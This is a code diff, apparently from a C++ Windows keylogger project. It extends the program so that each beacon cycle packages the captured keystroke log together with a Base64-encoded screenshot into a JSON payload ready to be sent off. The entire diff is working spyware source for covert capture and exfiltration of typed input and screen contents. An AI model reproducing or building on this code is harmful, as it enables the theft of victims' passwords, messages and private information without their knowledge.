@@ -2,21 +2,24 @@
 
 using json = nlohmann::json;
 
-std::string txt2json(std::string txtPath) {
-    std::ifstream inpFile(txtPath);
+std::string createJsonPayload(std::string logPath, std::string ssPath) {
+    std::ifstream inpFile(logPath);
     if (!inpFile.is_open()) {
         std::cerr << "Failed to open file" << std::endl;
         return "";
     }
 
     try {
-        std::string data(
+        std::string keylog(
             (std::istreambuf_iterator<char>(inpFile)),
             std::istreambuf_iterator<char>()
         );
 
+        std::string ss = Base64Encode(getRawBytes(ssPath));
+
         json j;
-        j["data"] = data;
+        j["kblog"] = keylog;
+        j["screenshot"] = ss;
 
         return j.dump(4);
     } catch (const json::parse_error& e) {
@@ -42,6 +45,36 @@ std::vector<BYTE> getRawBytes(const std::string& filePath) {
     }
 
     return buffer;
+}
+
+std::string Base64Encode(const std::vector<BYTE>& rawBytes) {
+    if (rawBytes.empty()) return "";
+
+    DWORD base64Len = 0;
+    const DWORD flags = CRYPT_STRING_BASE64 | CRYPT_STRING_NOCRLF;
+
+    if (!CryptBinaryToStringA(
+        rawBytes.data(),
+        static_cast<DWORD>(rawBytes.size()),
+        flags,
+        nullptr,
+        &base64Len)) {
+        return "";
+    }
+
+    std::string encoded(base64Len, '\0');
+
+    if (!CryptBinaryToStringA(
+        rawBytes.data(),
+        static_cast<DWORD>(rawBytes.size()),
+        flags,
+        &encoded[0],
+        &base64Len)) {
+        return "";
+    }
+
+    encoded.resize(base64Len);
+    return encoded;
 }
 
 std::wstring genRandomFilename(size_t length, const std::wstring& ext) {
@@ -160,7 +193,7 @@ void beaconLoop(std::string logPath) {
         SaveScreenToPNG(screenshotPath.data());
         std::wcout << "Successfully saved screenshot to: " << screenshotPath << std::endl;
 
-        std::string payloadToSend = txt2json(logPath);
+        std::string payloadToSend = createJsonPayload(logPath, wstr2str(screenshotPath));
         /*
         std::string debugPayload = R"(
             {
